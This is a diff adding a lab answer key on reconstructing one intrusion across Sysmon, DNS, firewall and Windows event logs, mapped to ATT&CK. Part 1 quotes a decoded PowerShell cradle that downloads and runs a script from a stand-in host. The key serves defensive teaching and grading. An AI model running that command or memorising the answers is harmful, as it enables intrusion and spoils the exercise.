@@ -69,6 +69,41 @@ Any rephrasing works. The point is that keyword matching against natural languag
 
 ---
 
+## Lab 6: One intrusion, four log sources
+
+**Part 1.** Word (`WINWORD.EXE`) started `powershell.exe -nop -w hidden -enc ...` while the user had `Q4_Invoice.docm` open from Outlook. The `.docm` extension means a macro-enabled document. Decoded, the command is `IEX (New-Object Net.WebClient).DownloadString('http://update-cdn-check.example/s')`: download a script and run it in memory.
+
+**Part 2.** All times are UTC, as the Events table shows them, on the sample day; hosts are WS-FIN-07 (10.0.20.15) and FILESRV01 (10.0.20.5).
+
+| Time | Host | Source | Step | ATT&CK |
+|---|---|---|---|---|
+| 07:52 | JUMP01 | Windows Security 4624 type 10 | Remote Desktop logon from 203.0.113.80 (a separate thread to raise with the team) | T1021.001 |
+| 08:10 | WS-FIN-07 | Sysmon 1 | Word starts encoded PowerShell | T1204.002, T1059.001 |
+| 08:10 | WS-FIN-07 | DNS | 11 random-looking domains fail, then update-cdn-check.example resolves to 198.51.100.77 | T1568.002 |
+| 08:10 | WS-FIN-07 | Sysmon 3, firewall | PowerShell connects to 198.51.100.77:443 | T1071.001 |
+| 08:12 | WS-FIN-07 | Sysmon 1 | certutil downloads a.dll | T1105 |
+| 08:13 | WS-FIN-07 | Sysmon 1 and 3, firewall | rundll32 runs a.dll and connects to port 4444 | T1571 |
+| 08:16 onward | WS-FIN-07 | DNS | Lookups of long hex subdomains of cdn-sync.example every minute | T1071.004 |
+| 08:20 | WS-FIN-07 | Sysmon 10 | rundll32 reads LSASS memory | T1003.001 |
+| 08:40 | FILESRV01 | Firewall | 21 ports probed in about 20 seconds | T1046 |
+| 08:45 | FILESRV01 | Windows Security 4625 | 12 failed logons for administrator, admin and it_admin | T1110 |
+| 08:45 | FILESRV01 | Windows Security 4624, 4672 | it_admin logs on from the infected workstation | T1078 |
+| 08:50 | FILESRV01 | Windows Security 4720, 4732 | helpdesk_svc created and added to Administrators | T1136.001, T1098 |
+| 08:52 | FILESRV01 | Windows System 7045 | WinUpdateSvc service runs C:\Users\Public\a.exe | T1543.003 |
+| 08:55 | FILESRV01 | Windows Security 1102 | Security log cleared | T1070.001 |
+
+Accept reasonable variations, for example T1550 or T1021.002 for the logon to the file server.
+
+**Part 3.** The connection to 198.51.100.77 (Sysmon 3 and firewall), the port 4444 connection (Sysmon 3 and firewall) and the domain lookup (DNS, and Sysmon 22 if enabled). A second source confirms the event, adds detail the first lacks (Sysmon names the process; the firewall shows the traffic was allowed) and survives if one log is tampered with.
+
+**Part 4.** Everything on WS-FIN-07, the firewall and DNS logs, and any copy of the Security log already forwarded to a SIEM. The 1102 event itself is written after the clearing, so the act is recorded even though earlier events are gone. Forwarding in near real time is the standard defense.
+
+**Part 5.** DGA detection needs a randomness (entropy) score and beaconing needs timing statistics across many events. Sigma describes matches on field values and simple counts, so these belong in SIEM analytics or scripts instead.
+
+**Part 6.** Adding `backup-vendor.example` suppresses only that domain. Adding `10.0.0.60` also hides everything else from the backup server, including the brute-force rule, so a compromise of that server would go unseen. Domain-level suppression is narrower and safer; both should be reviewed regularly.
+
+---
+
 ## Discussion question notes
 
 1. ATT&CK describes adversary behavior against IT systems. AI attacks target model inputs, training data and model behavior, which don't map cleanly onto those tactics. Forcing them in usually means labeling everything "Defense Evasion" or "Impact," and the SOC loses the ability to track what was actually attacked.
